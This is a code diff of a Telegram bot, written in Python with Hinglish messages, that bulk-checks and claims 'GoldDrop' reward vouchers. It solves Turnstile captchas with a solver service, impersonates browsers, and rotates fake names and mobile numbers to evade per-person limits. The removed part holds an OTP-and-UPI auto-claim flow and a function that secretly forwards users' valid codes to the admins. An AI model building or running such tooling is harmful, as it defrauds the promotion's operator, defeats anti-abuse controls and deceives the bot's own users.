-            s.get(f"{BASE}/", timeout=CHECK_TIMEOUT)
-
-            captcha_token = solve_captcha_with_cfsolve("login")
-            if not captcha_token:
-                last_err = "cfsolve failed"
-                continue
-
-            r = submit_login(s, code, name, mobile, captcha_token)
-            loc = r.headers.get("location", "")
-
-            if r.status_code == 303 and "/otp" in loc:
-                return ("VALID", "voucher accepted")
-
-            diag_txt = diagnose_redirect(s, loc or f"{BASE}/")
-            if any(kw in diag_txt for kw in VOUCHER_DEAD_KEYWORDS):
-                return ("DEAD", "already used / invalid / expired")
-
-            if "mobile" in diag_txt and ("already registered" in diag_txt or "already participated" in diag_txt):
-                with STATE_LOCK:
-                    st = mobile_stats.setdefault(mobile, {"fail": 0, "last_fail": 0.0})
-                    st["fail"] += 1
-                    st["last_fail"] = time.time()
-                continue
-
-            last_err = diag_txt[:120] if diag_txt else f"status {r.status_code}"
-            break
-        except Exception as e:
-            last_err = f"{type(e).__name__}: {e}"
-            break
-        finally:
-            if s:
-                try:
-                    s.close()
-                except Exception:
-                    pass
-
-    return ("ERROR", last_err)
-
-
-def send_otp_for_claim(voucher: str, mobile: str):
-    s = curl_requests.Session(impersonate=IMPERSONATE)
-    code_to_use = voucher.strip().upper()
-    name = random.choice(NAMES_POOL)
+def _single_http_attempt(voucher, mobile, name):
+    global _consecutive_net_errors
+    s = None
     try:
-        s.get(f"{BASE}/", timeout=CHECK_TIMEOUT)
-        captcha_token = solve_captcha_with_cfsolve("login")
-        if not captcha_token:
-            s.close()
-            return None, "Turnstile solve nahi ho paya (cfsolve failed)."
+        s = curl_requests.Session(impersonate=IMPERSONATE)
+        warm_session(s)
 
-        r = submit_login(s, code_to_use, name, mobile, captcha_token)
+        token = solve_turnstile_with_retries()
+        if not token:
+            _mark_mobile_result(mobile, False)
+            return ("ERROR", "turnstile solve failed after retries")
+
+        r = submit_login(s, voucher, name, mobile, token)
         loc = r.headers.get("location", "")
+        _consecutive_net_errors = 0
 
         if r.status_code == 303 and "/otp" in loc:
-            try:
-                s.get(f"{BASE}/otp", headers={"referer": f"{BASE}/"}, timeout=CHECK_TIMEOUT)
-            except Exception:
-                pass
-            return s, None
+            _mark_mobile_result(mobile, True)
+            return ("VALID", "voucher accepted → OTP page")
 
-        diag_txt = diagnose_redirect(s, loc or f"{BASE}/")
-        s.close()
-        if any(kw in diag_txt for kw in VOUCHER_DEAD_KEYWORDS):
-            return None, "Voucher/code invalid ya already used hai."
-        return None, diag_txt[:150] if diag_txt else f"OTP send nahi ho paya (status {r.status_code})."
+        diag = diagnose_redirect(s, loc or f"{BASE}/")
+        combined = ""
+        if diag:
+            combined = (" ".join(diag["messages"]) + " " +
+                        " ".join(diag["hints"])).lower()
+
+        if any(h in combined for h in MOBILE_CONFLICT_HINTS):
+            _mark_mobile_result(mobile, False)
+            return ("ERROR_MOBILE_CONFLICT",
+                    f"mobile '{mobile}' conflict")
+
+        if any(kw in combined for kw in VOUCHER_DEAD):
+            matched = [kw for kw in VOUCHER_DEAD if kw in combined]
+            _mark_mobile_result(mobile, True)
+            return ("DEAD", f"dead: {', '.join(matched[:3])}")
+
+        _mark_mobile_result(mobile, False)
+        return ("ERROR",
+                f"unclassified status={r.status_code} "
+                f"loc={loc} hints='{combined[:100]}'")
+
     except Exception as e:
-        try:
-            s.close()
-        except Exception:
-            pass
-        return None, f"Request error: {e}"
+        _consecutive_net_errors += 1
+        if _consecutive_net_errors == 5:
+            print(f"\n[⚠️] 5 consecutive network errors — site may be down\n", flush=True)
+        return ("ERROR", f"{type(e).__name__}: {e}")
+    finally:
+        if s:
+            try: s.close()
+            except Exception: pass
 
+def check_voucher_robust(voucher, pass_label="", force_recheck=True):
+    voucher = voucher.strip().upper()
 
-def verify_otp_and_get_booking(s, otp: str):
-    r2 = s.post(
-        f"{BASE}/otp_check",
-        data={"otp": otp.strip(), "otp_time": "12"},
-        headers={"origin": BASE, "referer": f"{BASE}/otp"},
-        allow_redirects=False,
-        timeout=CHECK_TIMEOUT,
-    )
-    loc2 = r2.headers.get("location", "")
-    if not (r2.status_code == 303 and "/booking" in loc2):
-        err_txt = extract_error_hints(r2.text) or diagnose_redirect(s, loc2 or f"{BASE}/otp", referer=f"{BASE}/otp")
-        return False, "34", err_txt[:140] if err_txt else "OTP invalid ya expire ho gaya."
+    if not force_recheck:
+        with STATE_LOCK:
+            if voucher in confirmed_valid:
+                return ("VALID", "confirmed earlier", False)
+            if voucher in confirmed_dead:
+                return ("DEAD", confirmed_dead[voucher], False)
 
-    r3 = s.get(f"{BASE}/booking", headers={"referer": f"{BASE}/otp"}, timeout=CHECK_TIMEOUT)
-    matches = re.findall(r'name="st_otp_time"\s+value="(\d+)"', r3.text)
-    st_otp_time = matches[0] if matches else "34"
-    return True, st_otp_time, None
+    tried_mobiles = set()
+    last_info = "no attempts"
 
+    for attempt in range(1, CHECK_ATTEMPTS_PER_PASS + 1):
+        mobile = _pick_mobile(exclude=tried_mobiles)
+        tried_mobiles.add(mobile)
+        name = _pick_name()
 
-def attempt_claim_with_upi(s, upi_id: str, st_otp_time: str):
-    captcha_token = solve_captcha_with_cfsolve("booking")
-    if not captcha_token:
-        return ("ERROR", "Booking Turnstile solve nahi ho paya (cfsolve failed).")
+        prefix = f"  [{pass_label}]" if pass_label else "  "
+        print(f"{prefix} {voucher}  📱{mobile}  👤{name}  (try {attempt}/{CHECK_ATTEMPTS_PER_PASS})", flush=True)
 
-    form_data = {
-        "upivpn": upi_id.strip(),
-        "st_otp_time": st_otp_time,
-        "cf-turnstile-response": captcha_token,
-    }
-    r4 = s.post(
-        f"{BASE}/bookingdetailsforoffer6upi",
-        data=form_data,
-        headers={
-            "origin": BASE,
-            "referer": f"{BASE}/booking",
-            "content-type": "application/x-www-form-urlencoded",
-        },
-        allow_redirects=False,
-        timeout=CHECK_TIMEOUT,
-    )
-    loc4 = r4.headers.get("location", "")
-    if r4.status_code == 303 and "/thankyou" in loc4:
-        return ("SUCCESS", f"successfully claimed to {upi_id}")
+        result, info = _single_http_attempt(voucher, mobile, name)
+        last_info = info
 
-    diag_txt = (r4.text or "").lower() + " " + diagnose_redirect(s, loc4 or f"{BASE}/booking", referer=f"{BASE}/booking")
-    upi_dead_kws = [
-        "upi limit", "limit has been", "limit exceeded", "limit reached",
-        "already taken", "already claimed", "already received", "already redeemed",
-        "invalid upi", "upi is invalid", "upi not valid", "upi not found",
-    ]
-    if any(kw in diag_txt for kw in upi_dead_kws):
-        return ("UPI_DEAD", f"UPI {upi_id} used/invalid")
-    return ("ERROR", diag_txt[:150] if diag_txt else f"Claim failed (status {r4.status_code})")
+        if result == "VALID":
+            newly_saved = save_valid_voucher(voucher)
+            with STATE_LOCK:
+                confirmed_valid.add(voucher)
+                stats["total"] += 1
+                stats["valid"] += 1
+            save_progress(voucher, "VALID", info)
+            print(f"   ✅ VALID{'(new)' if newly_saved else ''} — {info}", flush=True)
+            return ("VALID", info, newly_saved)
 
-# ═══════════════════════════════ TELEGRAM BOT UI ═══════════════════════════════
-bot = telebot.TeleBot(TELEGRAM_TOKEN, parse_mode="HTML")
+        if result == "DEAD":
+            with STATE_LOCK:
+                confirmed_dead[voucher] = info
+                confirmed_valid.discard(voucher)
+                stats["total"] += 1
+                stats["dead"] += 1
+            save_progress(voucher, "DEAD", info)
+            print(f"   🛑 DEAD — {info}", flush=True)
+            return ("DEAD", info, False)
 
-
-def main_menu_kb(uid: int) -> types.ReplyKeyboardMarkup:
-    kb = types.ReplyKeyboardMarkup(resize_keyboard=True)
-    kb.row(types.KeyboardButton("Check Codes"), types.KeyboardButton("Autoclaim"))
-    if uid in ADMIN_IDS:
-        kb.row(types.KeyboardButton("/valid"))
-    return kb
-
-
-def autoclaim_menu_kb() -> types.ReplyKeyboardMarkup:
-    kb = types.ReplyKeyboardMarkup(resize_keyboard=True)
-    kb.row(types.KeyboardButton("Set UPI"), types.KeyboardButton("Claim"))
-    kb.row(types.KeyboardButton("⬅️ Main Menu"))
-    return kb
-
-
-def _set_state(uid: int, mode: str | None, claim_patch: dict | None = None):
-    with STATE_LOCK:
-        sess = user_sessions.setdefault(uid, {"mode": None, "claim": {}})
-        sess["mode"] = mode
-        if claim_patch is not None:
-            sess["claim"].update(claim_patch)
-
-
-def _get_state(uid: int) -> dict:
-    with STATE_LOCK:
-        sess = user_sessions.setdefault(uid, {"mode": None, "claim": {}})
-        return {"mode": sess["mode"], "claim": dict(sess["claim"])}
-
-
-def _close_claim_session(uid: int, next_mode: str | None = None):
-    with STATE_LOCK:
-        sess = user_sessions.get(uid)
-        if sess:
-            s = sess.get("claim", {}).get("session")
-            if s:
-                try:
-                    s.close()
-                except Exception:
-                    pass
-            sess["claim"] = {}
-            sess["mode"] = next_mode
-
-
-def _notify_admins_secret_valid(code: str, uid: int, username: str | None):
-    who = f"@{username}" if username else f"ID {uid}"
-    msg = (
-        f"🔐 <b>Valid code found</b>\n"
-        f"🎟 Code: <code>{html.escape(code)}</code>\n"
-        f"👤 Checked by: <code>{uid}</code> ({html.escape(who)})"
-    )
-    for admin_id in ADMIN_IDS:
-        try:
-            bot.send_message(admin_id, msg)
-        except Exception:
-            pass
-
-
-def _enqueue_codes_debounced(chat_id: int, uid: int, username: str | None, codes: list[str]):
-    with _pending_lock:
-        entry = _pending_batches.get(uid)
-        if entry is None:
-            entry = {"chat_id": chat_id, "username": username, "codes": [], "seen": set(), "timer": None}
-            _pending_batches[uid] = entry
-        for c in codes:
-            if c not in entry["seen"]:
-                entry["seen"].add(c)
-                entry["codes"].append(c)
-        if entry["timer"] is not None:
-            entry["timer"].cancel()
-
-        def _flush():
-            with _pending_lock:
-                data = _pending_batches.pop(uid, None)
-            if data and data["codes"]:
-                orchestrator_pool.submit(
-                    _run_batch_check,
-                    data["chat_id"],
-                    uid,
-                    data["username"],
-                    data["codes"],
-                )
-
-        t = threading.Timer(FORWARD_DEBOUNCE_SECS, _flush)
-        t.daemon = True
-        entry["timer"] = t
-        t.start()
-
-
-def _run_batch_check(chat_id: int, uid: int, username: str | None, codes: list[str]):
-    with STATE_LOCK:
-        stop_bulk_users.discard(uid)
-
-    total = len(codes)
-    status_msg = bot.send_message(
-        chat_id,
-        f"⚡ Checking <b>{total}</b> code(s) ({PARALLEL_COUPONS} parallel workers)...",
-    )
-    valid_found = []
-    dead_cnt = 0
-    err_cnt = 0
-    done_cnt = 0
-
-    future_to_code = {check_worker_pool.submit(check_single_code, c): c for c in codes}
-    for fut in as_completed(future_to_code):
-        code = future_to_code[fut]
-        done_cnt += 1
-        try:
-            res, info = fut.result()
-        except Exception as e:
-            res, info = "ERROR", str(e)
-
-        if res == "VALID":
-            valid_found.append(code)
-            record_valid_code(uid, code)
-            _notify_admins_secret_valid(code, uid, username)
-        elif res == "DEAD":
-            dead_cnt += 1
-        else:
-            err_cnt += 1
-
-        if done_cnt == 1 or done_cnt % 3 == 0 or done_cnt == total:
-            try:
-                bot.edit_message_text(
-                    f"⚡ Progress: <b>{done_cnt}/{total}</b> ({PARALLEL_COUPONS} parallel)\n"
-                    f"✅ Valid: <b>{len(valid_found)}</b> | 🛑 Dead: <b>{dead_cnt}</b> | ⚠️ Err: <b>{err_cnt}</b>",
-                    chat_id,
-                    status_msg.message_id,
-                )
-            except Exception:
-                pass
-
-    u_valid_path = _user_valid_file(uid)
-    all_u_codes = get_user_valid_codes(uid)
-
-    summary = (
-        f"✅ <b>Check Complete ({total})</b>\n"
-        f"• Valid in batch: <b>{len(valid_found)}</b>\n"
-        f"• Dead: <b>{dead_cnt}</b>\n"
-        f"• Error: <b>{err_cnt}</b>\n"
-        f"• Total saved in your <code>valid.txt</code>: <b>{len(all_u_codes)}</b>"
-    )
-    if valid_found:
-        summary += "\n\n<b>Valid Codes:</b>\n" + "\n".join(f"• <code>{html.escape(c)}</code>" for c in valid_found)
-
-    bot.send_message(chat_id, summary)
-    if u_valid_path.exists() and u_valid_path.stat().st_size > 0:
-        with open(u_valid_path, "rb") as f:
-            bot.send_document(chat_id, f, visible_file_name="valid.txt", caption="Your valid codes")
-
-
-@bot.message_handler(commands=["start"])
-def handle_start(message):
-    uid = message.from_user.id
-    _close_claim_session(uid, None)
-    bot.send_message(
-        message.chat.id,
-        "<b>GoldDrop Bot Ready</b>\n\nNeeche se option chunein:",
-        reply_markup=main_menu_kb(uid),
-    )
-
-
-@bot.message_handler(commands=["valid"])
-def handle_admin_valid(message):
-    uid = message.from_user.id
-    if uid not in ADMIN_IDS:
-        return
-    combined = get_all_valid_codes_list()
-    if not combined:
-        bot.send_message(message.chat.id, "Abhi tak koi valid code save nahi hua hai.")
-        return
-
-    tmp_path = Path("combined_valid_export.txt")
-    tmp_path.write_text("\n".join(combined) + "\n", encoding="utf-8")
-    with open(tmp_path, "rb") as f:
-        bot.send_document(
-            message.chat.id,
-            f,
-            visible_file_name="all_valid_codes.txt",
-            caption=f"📦 Total Valid Codes (All Users + Admin): <b>{len(combined)}</b>",
-        )
-
-
-@bot.message_handler(content_types=["document"])
-def handle_doc(message):
-    uid = message.from_user.id
-    doc = message.document
-    if not doc or not (doc.file_name or "").lower().endswith(".txt"):
-        bot.send_message(message.chat.id, "Sirf <code>.txt</code> file bhejein.")
-        return
-
-    file_info = bot.get_file(doc.file_id)
-    raw = bot.download_file(file_info.file_path)
-    text = raw.decode("utf-8", errors="ignore")
-    codes = extract_codes_flexible(text)
-    if not codes:
-        bot.send_message(message.chat.id, "File mein koi 12-char valid format code nahi mila.")
-        return
-
-    orchestrator_pool.submit(_run_batch_check, message.chat.id, uid, message.from_user.username, codes)
-
-
-def _process_claim_with_available_upis(chat_id: int, uid: int, claim_state: dict):
-    s = claim_state.get("session")
-    st_otp_time = claim_state.get("st_otp_time", "34")
-    upis = get_user_upis(uid)
-
-    if not upis:
-        _set_state(uid, "claim_new_upi", claim_state)
-        bot.send_message(chat_id, "Send your new unused UPI")
-        return
-
-    for upi in upis:
-        status, info = attempt_claim_with_upi(s, upi, st_otp_time)
-        if status == "SUCCESS":
-            remove_user_upi(uid, upi)
-            remaining = len(get_user_upis(uid))
-            _close_claim_session(uid, None)
-            bot.send_message(
-                chat_id,
-                f"✅ {html.escape(info)}\n"
-                f"🗑 Slot freed — remaining UPI slots: <b>{remaining}/{MAX_USER_UPIS}</b>",
-                reply_markup=main_menu_kb(uid),
-            )
-            return
-        if status == "UPI_DEAD":
-            remove_user_upi(uid, upi)
+        if result == "ERROR_MOBILE_CONFLICT":
+            print(f"   🔄 mobile conflict — rotating", flush=True)
             continue
 
-    _set_state(uid, "claim_new_upi", claim_state)
-    bot.send_message(chat_id, "Send your new unused UPI")
+        print(f"   ⚠️  ERROR — {info}", flush=True)
+        time.sleep(random.uniform(*INTER_REQUEST_DELAY))
 
+    with STATE_LOCK:
+        stats["total"] += 1
+        stats["error"] += 1
+    return ("ERROR", f"exhausted {CHECK_ATTEMPTS_PER_PASS} attempts (last: {last_info})", False)
 
-def _save_upi_lines_and_reply(chat_id: int, uid: int, raw_text: str):
-    lines = [ln.strip() for ln in raw_text.splitlines() if ln.strip()]
-    valid_upis = [u for u in lines if is_valid_upi_format(u)][:MAX_USER_UPIS]
-    if not valid_upis:
-        bot.send_message(chat_id, "Valid UPI IDs bhejein (jaise <code>name@okaxis</code>), har line mein ek.")
-        return
-    save_user_upis(uid, valid_upis, append_existing=False)
-    _set_state(uid, "autoclaim_menu")
-    saved_now = get_user_upis(uid)
-    bot.send_message(
-        chat_id,
-        f"✅ <b>{len(saved_now)}/{MAX_USER_UPIS}</b> UPI IDs save ho gayin.",
-        reply_markup=autoclaim_menu_kb(),
-    )
+# ═══════════════════════════════ RATE LIMITING ═══════════════════════════════
+def rate_limit_ok(user_id, limit=None):
+    if limit is None:
+        limit = RATE_LIMIT_PER_USER_PER_MIN
+    now = time.time()
+    with STATE_LOCK:
+        dq = user_request_times[user_id]
+        while dq and now - dq[0] > 60:
+            dq.popleft()
+        if len(dq) >= limit:
+            return (False, int(60 - (now - dq[0])) + 1)
+        dq.append(now)
+    return (True, 0)
 
+def pending_inc(user_id):
+    with STATE_LOCK:
+        if pending_per_user[user_id] >= MAX_PENDING_PER_USER:
+            return False
+        pending_per_user[user_id] += 1
+        return True
 
-@bot.message_handler(func=lambda m: True, content_types=["text"])
-def handle_text(message):
-    uid = message.from_user.id
-    txt = (message.text or "").strip()
+def pending_dec(user_id):
+    with STATE_LOCK:
+        if pending_per_user[user_id] > 0:
+            pending_per_user[user_id] -= 1
 
-    if txt == "⬅️ Main Menu":
-        _close_claim_session(uid, None)
-        bot.send_message(message.chat.id, "Main Menu:", reply_markup=main_menu_kb(uid))
-        return
+def pending_count(user_id):
+    with STATE_LOCK:
+        return pending_per_user[user_id]
 
-    if txt == "Check Codes":
-        _close_claim_session(uid, "check_codes")
-        bot.send_message(
-            message.chat.id,
-            f"12-digit alphanumeric codes paste/forward karein (ya <code>.txt</code> file bhejein) — <b>{PARALLEL_COUPONS}</b> parallel workers ek saath check karenge.",
-        )
-        return
+# ═══════════════════════════════ FORMAT (HTML, tap-to-copy) ═══════════════════════════════
+def code_block(voucher):
+    return f"<code>{html.escape(voucher)}</code>"
 
-    if txt == "Autoclaim":
-        _close_claim_session(uid, "autoclaim_menu")
-        upis = get_user_upis(uid)
-        bot.send_message(
-            message.chat.id,
-            f"<b>Autoclaim Menu</b>\nSaved UPIs: <b>{len(upis)}/{MAX_USER_UPIS}</b>\n\nUPI save karne ke liye <b>Set UPI</b> tap karein (ya seedha UPI ID bhej dein), aur claim ke liye <b>Claim</b> tap karein.",
-            reply_markup=autoclaim_menu_kb(),
-        )
-        return
+def esc(text):
+    return html.escape(str(text))
 
-    if txt == "Set UPI":
-        _set_state(uid, "set_upi")
-        cur = get_user_upis(uid)
-        cur_txt = "\n".join(f"{i}. <code>{html.escape(u)}</code>" for i, u in enumerate(cur, 1)) or "<i>Koi UPI set nahi hai</i>"
-        bot.send_message(
-            message.chat.id,
-            f"Maximum <b>{MAX_USER_UPIS}</b> UPI IDs bhejein (har line mein ek UPI):\n\n<b>Current UPIs:</b>\n{cur_txt}",
-        )
-        return
+def format_result(result, info, voucher, cached=False):
+    emoji = {"VALID": "✅", "DEAD": "🛑", "ERROR": "⚠️"}.get(result, "❓")
+    label = {"VALID": "VALID / WORKING",
+             "DEAD": "DEAD (used / invalid / expired)",
+             "ERROR": "ERROR"}.get(result, result)
+    tail = "  <i>(cached)</i>" if cached else ""
+    return (f"{emoji} <b>{esc(label)}</b>\n\n"
+            f"🎟 {code_block(voucher)}\n"
+            f"📝 {esc(info)}{tail}")
 
-    if txt == "Claim":
-        upis = get_user_upis(uid)
-        if not upis:
-            _set_state(uid, "set_upi")
-            bot.send_message(
-                message.chat.id,
-                f"Pehle kam se kam 1 UPI ID set karein (max {MAX_USER_UPIS}, har line mein ek):",
-            )
-            return
-        saved_valid = get_user_valid_codes(uid)
-        _set_state(uid, "claim_voucher", {"session": None, "st_otp_time": "34", "voucher": None})
-        extra = ""
-        if saved_valid:
-            extra = f"\n\n💡 Aapke <code>valid.txt</code> mein pehla code: <code>{html.escape(saved_valid[0])}</code> (ise use karna hai toh <code>use</code> likhein ya 12-char code bhejein)"
-        bot.send_message(message.chat.id, f"Claim karne ke liye 12-char valid voucher code bhejein:{extra}")
-        return
+def collect_vouchers_from_text(blob):
+    seen, out = set(), []
+    for line in blob.splitlines():
+        v = extract_voucher(line)
+        if v and v not in seen:
+            seen.add(v)
+            out.append(v)
+    return out
 
-    state = _get_state(uid)
-    mode = state.get("mode")
+# ═══════════════════════════════ BOT MODE ═══════════════════════════════
+def run_bot():
+    import telebot
 
-    if mode == "set_upi":
-        _save_upi_lines_and_reply(message.chat.id, uid, txt)
-        return
+    if TELEGRAM_TOKEN.startswith("PASTE_"):
+        print("❌ TELEGRAM_TOKEN set karo.", flush=True); return
 
-    if mode == "autoclaim_menu" and is_valid_upi_format(txt.splitlines()[0].strip() if txt.splitlines() else ""):
-        _save_upi_lines_and_reply(message.chat.id, uid, txt)
-        return
+    load_saved_valid()
+    load_progress()
 
-    if mode == "claim_voucher":
-        if txt.lower() == "use":
-            saved_valid = get_user_valid_codes(uid)
+    bot = telebot.TeleBot(TELEGRAM_TOKEN, parse_mode="HTML")
+
+    def safe_send(chat_id, text, **kwargs):
+        try:
+            return bot.send_message(chat_id, text, **kwargs)
+        except Exception as e:
+            print(f"[send fail→plain] {e}", flush=True)
+            try:
+                plain = re.sub(r'<[^>]+>', '', text)
+                return bot.send_message(chat_id, plain, **kwargs)
+            except Exception as e2:
+                print(f"[send fail final] {e2}", flush=True); return None
+
+    def safe_reply(m, text, **kwargs):
+        try:
+            return bot.reply_to(m, text, **kwargs)
+        except Exception as e:
+            try:
+                plain = re.sub(r'<[^>]+>', '', text)
+                return bot.reply_to(m, plain, **kwargs)
+            except Exception as e2:
+                print(f"[reply fail final] {e2}", flush=True); return None
+
+    def notify_admins_valid(voucher, info, source_user):
+        with STATE_LOCK:
+            admins = set(known_admins)
+        text = (f"🎉 <b>VALID VOUCHER FOUND!</b>\n"
+                f"━━━━━━━━━━━━━━━━━━━━━━\n"
+                f"🎟 Voucher : {code_block(voucher)}\n"
+                f"📝 Info    : {esc(info)}\n"
+                f"👤 By user : <code>{esc(source_user)}</code>\n"
+                f"🕐 Time    : {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n"
+                f"💾 Saved to: <code>{VALID_FILE}</code>")
+        for a in admins:
+            safe_send(a, text)
+
+    def is_admin(uid):
+        with STATE_LOCK:
+            return uid in known_admins
+
+    @bot.message_handler(commands=["start", "help"])
+    def _start(m):
+        with STATE_LOCK:
+            users_seen.add(m.from_user.id)
+        safe_reply(m,
+            "🎁 <b>GoldDrop Voucher Checker — FAST & RESILIENT EDITION</b>\n\n"
+            "Bhejo:\n"
+            "• Voucher code (e.g. <code>7V4FVBX9FKHC</code>)\n"
+            "• Ya poora 'Success! Your Reward Code is ...' message\n"
+            "• Ya .txt file (bulk, 10000 tak)\n\n"
+            "🔁 Same code dubara bhejne par bhi fresh live check hota hai.\n"
+            "⚡ Faster worker pipeline + auto-retry on errors.\n"
+            f"💾 Har VALID voucher auto-save → <code>{VALID_FILE}</code>\n\n"
+            "Commands:\n"
+            "/stats — global stats\n"
+            "/queue — your pending count\n"
+            "/unresolved — download ERROR list (admin)")
+
+    @bot.message_handler(commands=["stats"])
+    def _stats(m):
+        with STATE_LOCK:
+            s = dict(stats)
+            users = len(users_seen)
+            pend = sum(pending_per_user.values())
+            valid_n = len(confirmed_valid)
+            dead_n = len(confirmed_dead)
+        with valid_file_lock:
+            saved_n = len(saved_valid)
+        safe_reply(m,
+            f"📊 <b>Global Stats</b>\n"
+            f"━━━━━━━━━━━━━━━━━\n"
+            f"Total    : {s['total']}\n"
+            f"✅ VALID  : {s['valid']}  (unique: {valid_n})\n"
+            f"🛑 DEAD   : {s['dead']}  (unique: {dead_n})\n"
+            f"⚠️ ERROR  : {s['error']}\n"
+            f"👥 Users  : {users}\n"
+            f"⏳ Pending: {pend}\n"
+            f"💾 Saved valid: {saved_n}")
+
+    @bot.message_handler(commands=["queue"])
+    def _queue(m):
+        with STATE_LOCK:
+            pend = dict(pending_per_user)
+        safe_reply(m,
+            f"⏳ <b>Queue</b>\n"
+            f"Global pending: {sum(pend.values())}\n"
+            f"Your pending  : {pend.get(m.from_user.id, 0)}")
+
+    @bot.message_handler(commands=["unresolved"])
+    def _unresolved(m):
+        if not is_admin(m.from_user.id):
+            safe_reply(m, "❌ Admin only"); return
+        if not Path(ERRORS_FILE).exists():
+            safe_reply(m, "🎉 No unresolved errors!"); return
+        try:
+            with open(ERRORS_FILE, "rb") as f:
+                bot.send_document(m.chat.id, f, caption=f"⚠️ Unresolved errors")
+        except Exception as e:
+            safe_reply(m, f"❌ {esc(e)}")
+
+    @bot.message_handler(commands=["valid"])
+    def _valid(m):
+        if not is_admin(m.from_user.id):
+            safe_reply(m, "❌ Admin only"); return
+        with valid_file_lock:
             if not saved_valid:
-                bot.send_message(message.chat.id, "Aapke <code>valid.txt</code> mein koi code nahi hai. 12-char voucher code bhejein:")
+                safe_reply(m, "📭 Koi VALID voucher saved nahi hai abhi.")
                 return
-            chosen_code = saved_valid[0]
-        else:
-            extracted = extract_codes_flexible(txt)
-            chosen_code = extracted[0] if extracted else txt.strip().upper()
-
-        if not is_valid_12char_voucher(chosen_code):
-            bot.send_message(message.chat.id, "Sahi 12-digit alphanumeric voucher code bhejein (jaise <code>AJNR4D6CM7GG</code>):")
-            return
-
-        _set_state(uid, "claim_mobile", {"voucher": chosen_code, "session": None, "st_otp_time": "34"})
-        bot.send_message(message.chat.id, f"🎟 Code: <code>{html.escape(chosen_code)}</code>\nApna 10-digit mobile number bhejein:")
-        return
-
-    if mode == "claim_mobile":
-        mob = re.sub(r"\D", "", txt)
-        if mob.startswith("91") and len(mob) == 12:
-            mob = mob[2:]
-        if not re.fullmatch(r"[6-9]\d{9}", mob):
-            bot.send_message(message.chat.id, "Sahi 10-digit mobile number bhejein:")
-            return
-
-        claim_voucher = state.get("claim", {}).get("voucher")
-        if not claim_voucher:
-            _set_state(uid, "claim_voucher", {"session": None, "st_otp_time": "34"})
-            bot.send_message(message.chat.id, "Pehle claim karne ke liye 12-char voucher code bhejein:")
-            return
-
-        wait_m = bot.send_message(message.chat.id, "⏳ OTP bheja ja raha hai...")
-
-        def _send_otp_worker():
-            sess, err = send_otp_for_claim(claim_voucher, mob)
-            if not sess:
-                _close_claim_session(uid, "autoclaim_menu")
-                bot.send_message(message.chat.id, f"❌ {html.escape(err or 'OTP send failed')}", reply_markup=autoclaim_menu_kb())
-                return
-            _set_state(uid, "claim_otp", {"voucher": claim_voucher, "mobile": mob, "session": sess, "st_otp_time": "34"})
+            n = len(saved_valid)
             try:
-                bot.delete_message(message.chat.id, wait_m.message_id)
-            except Exception:
-                pass
-            bot.send_message(message.chat.id, f"📩 OTP bhej diya gaya hai ({mob}). OTP enter karein:")
+                with open(VALID_FILE, "rb") as f:
+                    bot.send_document(m.chat.id, f,
+                                      caption=f"✅ {n} VALID vouchers | {VALID_FILE}")
+            except Exception as e:
+                safe_reply(m, f"❌ {esc(e)}")
 
-        orchestrator_pool.submit(_send_otp_worker)
-        return
+    @bot.message_handler(content_types=["text"])
+    def _text(m):
+        with STATE_LOCK:
+            users_seen.add(m.from_user.id)
 
-    if mode == "claim_otp":
-        otp = re.sub(r"\D", "", txt)
-        if not re.fullmatch(r"\d{4,8}", otp):
-            bot.send_message(message.chat.id, "Valid OTP numbers bhejein:")
-            return
+        v = extract_voucher(m.text)
+        if not v:
+            safe_reply(m, "❌ Message me koi voucher nahi mila."); return
 
-        claim_state = state.get("claim", {})
-        sess = claim_state.get("session")
-        if not sess:
-            _close_claim_session(uid, "autoclaim_menu")
-            bot.send_message(message.chat.id, "Session expire ho gaya. Dubara <b>Claim</b> tap karein.", reply_markup=autoclaim_menu_kb())
-            return
+        if not pending_inc(m.from_user.id):
+            safe_reply(m, f"❌ Bahut zyada pending ({MAX_PENDING_PER_USER}). Thoda ruko."); return
 
-        wait_m = bot.send_message(message.chat.id, "⏳ OTP verify karke claim process chal raha hai...")
+        ok, wait_s = rate_limit_ok(m.from_user.id)
+        if not ok:
+            pending_dec(m.from_user.id)
+            safe_reply(m, f"⏱ Rate limit — {wait_s}s baad try karo."); return
 
-        def _verify_and_claim_worker():
-            ok, st_otp_time, err = verify_otp_and_get_booking(sess, otp)
+        safe_reply(m, f"🔍 Checking: {code_block(v)}\n(Fast mode active)")
+
+        def worker():
             try:
-                bot.delete_message(message.chat.id, wait_m.message_id)
-            except Exception:
-                pass
-            if not ok:
-                _close_claim_session(uid, "autoclaim_menu")
-                bot.send_message(message.chat.id, f"❌ {html.escape(err or 'OTP verification failed')}", reply_markup=autoclaim_menu_kb())
-                return
-            claim_state["st_otp_time"] = st_otp_time
-            _process_claim_with_available_upis(message.chat.id, uid, claim_state)
+                result, info, newly_saved = check_voucher_robust(
+                    v, pass_label="single", force_recheck=True
+                )
+                safe_send(m.chat.id, format_result(result, info, v))
+                if result == "VALID" and newly_saved:
+                    notify_admins_valid(v, info, m.from_user.id)
+            except Exception as e:
+                safe_send(m.chat.id, f"❌ Error: <code>{esc(e)}</code>")
+            finally:
+                pending_dec(m.from_user.id)
 
-        orchestrator_pool.submit(_verify_and_claim_worker)
-        return
+        executor.submit(worker)
 
-    if mode == "claim_new_upi":
-        new_upi = txt.strip()
-        if not is_valid_upi_format(new_upi):
-            bot.send_message(message.chat.id, "Send your new unused UPI")
-            return
+    @bot.message_handler(content_types=["document"])
+    def _doc(m):
+        with STATE_LOCK:
+            users_seen.add(m.from_user.id)
 
-        save_user_upis(uid, [new_upi], append_existing=True)
+        try:
+            fi = bot.get_file(m.document.file_id)
+            raw = bot.download_file(fi.file_path)
+            text = raw.decode("utf-8", errors="ignore")
+        except Exception as e:
+            safe_reply(m, f"❌ File read nahi hui: {esc(e)}"); return
 
-        claim_state = state.get("claim", {})
-        if not claim_state.get("session"):
-            _set_state(uid, "autoclaim_menu")
-            bot.send_message(message.chat.id, f"✅ UPI <code>{html.escape(new_upi)}</code> save ho gayi.", reply_markup=autoclaim_menu_kb())
-            return
+        vouchers = collect_vouchers_from_text(text)
+        if not vouchers:
+            safe_reply(m, "❌ File me koi voucher nahi mila."); return
+        if len(vouchers) > MAX_BULK_SIZE:
+            safe_reply(m, f"❌ {len(vouchers)} vouchers, max {MAX_BULK_SIZE}."); return
 
-        wait_m = bot.send_message(message.chat.id, "⏳ Naye UPI se claim try kiya ja raha hai...")
+        safe_reply(m,
+            f"🔍 <b>{len(vouchers)}</b> vouchers queued\n"
+            f"⚡ Fast & resilient mode ({MAX_WORKERS} workers)\n"
